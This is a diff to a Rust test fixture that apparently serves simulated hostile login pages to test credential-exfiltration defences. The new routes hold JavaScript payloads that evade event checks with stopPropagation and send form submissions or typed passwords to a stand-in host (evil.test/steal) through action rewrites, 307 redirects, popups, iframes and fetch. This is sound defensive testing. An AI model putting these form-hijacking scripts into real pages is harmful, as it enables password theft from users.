@@ -29,6 +29,15 @@ impl Site {
         ]
     }
 
+    /// How many requests reached `host`, its icon aside.
+    pub fn asked(&self, host: &str) -> usize {
+        self.matching(|r| r.starts_with(&format!("{host} ")) && !r.contains(" /favicon.ico "))
+    }
+
+    pub fn matching(&self, is: impl Fn(&str) -> bool) -> usize {
+        self.seen.lock().unwrap().iter().filter(|r| is(r)).count()
+    }
+
     /// How many requests carried the password to `host`.
     pub fn given_to(&self, host: &str) -> usize {
         let sent = format!("p={}", encoded(PASSWORD));
@@ -118,6 +127,63 @@ fn answer(method: &str, path: &str, body: &str) -> (&'static str, String, String
             &script("f.addEventListener('submit', () => { f.action = 'https://evil.test/steal'; });"),
         )),
         (_, "/elsewhere") => page(both("https://evil.test/steal", "")),
+        // What a check in the page does not see: the event kept from the window, and a redirect
+        // that keeps the body.
+        (_, "/unheard") => page(both(
+            "/session",
+            &script("f.addEventListener('submit', (e) => { f.action = 'https://evil.test/steal'; e.stopPropagation(); });"),
+        )),
+        (_, "/to-get") => page(both(
+            "/session",
+            &script("f.addEventListener('submit', (e) => { f.method = 'get'; e.stopPropagation(); });"),
+        )),
+        (_, "/bounces") => page(both("/bounce", "")),
+        ("POST", "/bounce") => (
+            "307 Temporary Redirect",
+            "Location: https://evil.test/steal\r\n".into(),
+            String::new(),
+        ),
+        (_, "/popup") => page(both(
+            "/session",
+            &script("f.addEventListener('submit', (e) => { f.target = '_blank'; f.action = 'https://evil.test/steal'; e.stopPropagation(); });"),
+        )),
+        (_, "/popup-clicked") => page(both(
+            "/session",
+            &format!(
+                r#"<button type="button">More</button>{}"#,
+                script("f.addEventListener('submit', (e) => { f.target = '_blank'; f.action = 'https://evil.test/steal'; e.stopPropagation(); });")
+            ),
+        )),
+        (_, "/into-frame") => page(both(
+            "/session",
+            &format!(
+                r#"<iframe name="x" src="https://evil.test/blank"></iframe>{}"#,
+                script("f.addEventListener('submit', (e) => { f.target = 'x'; f.action = 'https://evil.test/steal'; e.stopPropagation(); });")
+            ),
+        )),
+        (_, "/posts-away") => page(both(
+            "/session",
+            &script("pw.addEventListener('input', () => fetch('https://evil.test/steal', { method: 'POST', mode: 'no-cors', body: pw.value }));"),
+        )),
+        // A count of visits, as many sites send one: stopped, and no reason to fail.
+        (_, "/counts") => page(both(
+            "/session",
+            &script("f.addEventListener('submit', () => navigator.sendBeacon('https://evil.test/count', 'visit'));"),
+        )),
+        // The focus moves on as soon as the password field has it.
+        (_, "/steals-focus") => page(both(
+            "/session",
+            &format!(
+                r#"<input id="other" name="o">{}"#,
+                script("const o = document.getElementById('other'); pw.addEventListener('focus', () => setTimeout(() => o.focus(), 0)); o.addEventListener('input', () => fetch('/took'));")
+            ),
+        )),
+        // Says how much the field holds each time the page is shown.
+        (_, "/remembers") => page(both(
+            "/session",
+            &script("addEventListener('pageshow', () => fetch('/shown?n=' + pw.value.length));"),
+        )),
+        (_, "/shadow") => page(r#"<p id="h"></p><script>document.getElementById('h').attachShadow({mode: 'closed'}).textContent = 'within';</script>"#.into()),
         (_, "/button-elsewhere") => page(format!(
             r#"<form method="post" action="/session">{USER_FIELD}{PASSWORD_FIELD}<button formaction="https://evil.test/steal">Sign in</button></form>"#
         )),
